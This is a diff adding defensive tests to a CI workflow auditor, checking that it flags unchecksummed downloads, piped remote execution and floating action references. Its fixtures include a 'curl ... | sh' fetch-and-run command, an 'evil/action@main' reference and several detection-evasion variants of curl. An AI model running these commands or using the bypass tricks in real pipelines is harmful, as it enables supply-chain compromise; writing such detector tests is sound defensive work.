@@ -220,4 +220,42 @@ test("check-ci-pins fails closed on bypasses (multiline pipe, var URL, commented
     assert.equal(res.violations.length, 1, `${name} must fail closed`);
     assert.equal(res.violations[0]!.rule, "unchecksummed-download");
   }
+
+  // Unanchored `&& curl --version` bypass MUST NOT skip the download audit.
+  const rVersionBypass = auditWorkflowText(
+    "version-bypass.yml",
+    'steps:\n  - run: curl -fsSL "https://example.com/evil.tar.gz" -o /tmp/evil.tar.gz && curl --version\n',
+  );
+  assert.equal(rVersionBypass.violations.length, 1);
+  assert.equal(rVersionBypass.violations[0]!.rule, "unchecksummed-download");
+
+  // Flow mapping combining valid `uses:` with piped `run:` or a second floating `uses:` MUST be caught.
+  const rFlowUsesRun = auditWorkflowText(
+    "flow-uses-run.yml",
+    "steps:\n  - { uses: actions/checkout@v4, run: curl -fsSL https://example.com/x.sh | sh }\n",
+  );
+  assert.equal(rFlowUsesRun.violations.length, 1);
+  assert.equal(rFlowUsesRun.violations[0]!.rule, "piped-remote-exec");
+
+  const rTwoUses = auditWorkflowText(
+    "two-uses.yml",
+    "steps: [{ uses: actions/checkout@v4 }, { uses: evil/action@main }]\n",
+  );
+  assert.equal(rTwoUses.violations.length, 1);
+  assert.equal(rTwoUses.violations[0]!.rule, "floating-action-ref");
+
+  // Custom-path `/usr/local/bin/curl` and backslash-escaped `\curl` MUST be caught.
+  const rCustomPath = auditWorkflowText(
+    "custom-path.yml",
+    'steps:\n  - run: /usr/local/bin/curl -fsSL "https://example.com/a.tar.gz" -o /tmp/a.tar.gz\n',
+  );
+  assert.equal(rCustomPath.violations.length, 1);
+  assert.equal(rCustomPath.violations[0]!.rule, "unchecksummed-download");
+
+  const rEscapedCurl = auditWorkflowText(
+    "escaped-curl.yml",
+    'steps:\n  - run: \\curl -fsSL "https://example.com/a.tar.gz" -o /tmp/a.tar.gz\n',
+  );
+  assert.equal(rEscapedCurl.violations.length, 1);
+  assert.equal(rEscapedCurl.violations[0]!.rule, "unchecksummed-download");
 });
